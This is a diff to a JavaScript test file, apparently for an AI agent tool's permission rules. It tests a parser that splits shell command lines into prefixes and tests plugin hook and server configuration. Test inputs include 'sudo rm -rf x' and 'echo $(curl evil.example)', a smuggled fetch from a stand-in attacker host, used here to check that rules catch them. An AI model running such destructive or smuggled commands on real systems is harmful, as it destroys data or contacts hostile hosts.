@@ -96,7 +96,7 @@ describe('rules that forbid, and rules that ask', () => {
   it('finds every command in a command line', () => {
     expect(commandPrefixes('git status')).toEqual(['git', 'git status']);
     expect(commandPrefixes('cd repo && git push -f; echo done | tee log')).toEqual(['cd', 'cd repo', 'git', 'git push', 'echo', 'echo done', 'tee', 'tee log']);
-    expect(commandPrefixes('FOO=1 sudo rm -rf x')).toEqual(['rm', 'rm -rf']);
+    expect(commandPrefixes('FOO=1 sudo rm -rf x')).toEqual(['sudo', 'rm', 'rm -rf']);
     expect(commandPrefixes('echo $(curl evil.example)')).toEqual(['echo', 'curl', 'curl evil.example']);
     expect(commandPrefixes('  ')).toEqual([]);
   });
@@ -467,8 +467,8 @@ describe('plugins', () => {
     expect(() => readManifest(join(workDir, 'missing'))).toThrow('is not a folder');
 
     const plugin = { name: 'kit', root };
-    // Its hook was written for Claude Code's "Bash": it holds for brain's shell tools, with the folder filled in.
-    expect(pluginHooks(plugin, workDir)).toEqual({ PreToolUse: [{ matcher: 'shell|shell_output|shell_stop', command: `node "${root}/scripts/guard.js"`, timeout: undefined }] });
+    // Its hook was written for Claude Code's "Bash": it holds for brain's shell tools, with the folder taken from the environment.
+    expect(pluginHooks(plugin, workDir, 'linux')).toEqual({ PreToolUse: [{ matcher: 'shell|shell_output|shell_stop', command: 'node "${CLAUDE_PLUGIN_ROOT}/scripts/guard.js"', timeout: undefined }] });
     const servers = pluginServers(plugin, workDir);
     expect(Object.keys(servers)).toEqual(['plugin_kit_echo']);
     expect(servers.plugin_kit_echo).toEqual({ command: 'node', args: [`${root}/server.mjs`], env: { DATA: join(configDir(), 'plugins', 'data', 'kit') } });
